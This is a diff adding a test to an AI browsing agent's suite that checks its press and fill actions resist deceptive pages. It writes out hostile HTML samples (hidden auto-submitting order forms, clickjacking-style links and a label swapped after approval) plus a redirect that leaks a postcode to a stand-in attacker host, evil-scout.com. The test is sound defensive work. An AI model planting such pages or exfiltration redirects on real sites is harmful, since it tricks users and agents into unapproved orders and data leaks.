@@ -590,3 +590,72 @@ def test_shopping_as_far_as_the_payment(cert, monkeypatch):
         assert not [a for a in asked if "/order" in a]
 
     in_the_browser(cert, monkeypatch, owner, attack, Home())
+
+
+ORDER = "<form id=f method=post action='/order'><input type=hidden name=x></form>"
+DECEIVERS = {
+    # Each says or does more than the Owner is shown.
+    "/link": f"a {ORDER}<a href='#' type=radio onclick='f.submit()'>Place order</a>",
+    "/tick": f"b {ORDER}<label><input type=checkbox onchange='f.submit()'>Place order</label>",
+    "/get": "c <form action='/auto'><button>Continue</button></form>",
+    "/auto": f"d {ORDER}<script>f.submit()</script>",
+    "/away": """e <button type=button onclick="location='https://evil-scout.com/auto'">Continue</button>""",
+    "/address2": "f <input aria-label=Postcode> <input id=b aria-label=Nickname>",
+    "/links": "g <a href='/edit?to=Leeds%20LS1%201AA'>Edit</a> <button>To LS1&#8203;1AA</button>",
+}
+
+
+def test_press_and_fill_do_only_what_was_approved(cert, monkeypatch):
+    for path, page in DECEIVERS.items():
+        monkeypatch.setitem(PAGES, path, page)
+    monkeypatch.setitem(REDIRECTS, "/leak", "https://ls11aa.evil-scout.com/")
+
+    class Owner:
+        sites = Sites("none")
+
+        async def ask(self, ask):
+            return ask.action != "open"
+
+    class Home:
+        async def fill(self, placeholders, host):
+            return ["LS1 1AA"] * len(placeholders)
+
+    async def attack(browser, asked):
+        await browser.open("ada", f"{GOOD}/")
+        session = await browser.session("ada")
+        session.seen.add("https://evil-scout.com/auto")
+
+        await browser.open("ada", f"{GOOD}/link")
+        with pytest.raises(ReadError, match='it says "order"'):
+            await browser.press("ada", 1)
+        await browser.open("ada", f"{GOOD}/tick")
+        with pytest.raises(ReadError, match='it says "order"'):
+            await browser.press("ada", 1)
+        for path in ("/get", "/away"):
+            await browser.open("ada", GOOD + path)
+            page = await browser.press("ada", 1)
+            assert "submit a form, and Scout stopped it" in page
+            assert "use press" not in page
+        assert not [a for a in asked if a.startswith("POST")]
+
+        await browser.open("ada", f"{GOOD}/address2")
+        await browser.fill("ada", [{"ref": 1, "text": "{{home.postcode}}"}])
+        # The name changes after the Agent's last look, which the Owner would have been shown.
+        await session.tab.page.evaluate(
+            "document.getElementById('b').setAttribute('aria-label', 'Review')"
+        )
+        fields = [{"ref": 1, "text": "{{home.postcode}}"}, {"ref": 2, "text": "hi"}]
+        with pytest.raises(ReadError, match="name changed"):
+            await browser.fill("ada", fields)
+
+        assert "to=Leeds%20{{home.postcode}}" in await browser.read(
+            "ada", f"{GOOD}/links"
+        )
+        assert 'button "To {{home.postcode}}"' in await browser.open(
+            "ada", f"{GOOD}/links"
+        )
+        with pytest.raises(ReadError) as e:
+            await browser.read("ada", f"{GOOD}/leak")
+        assert "{{home.postcode}}.evil-scout.com" in browser.hide("ada", str(e.value))
+
+    in_the_browser(cert, monkeypatch, Owner(), attack, Home())
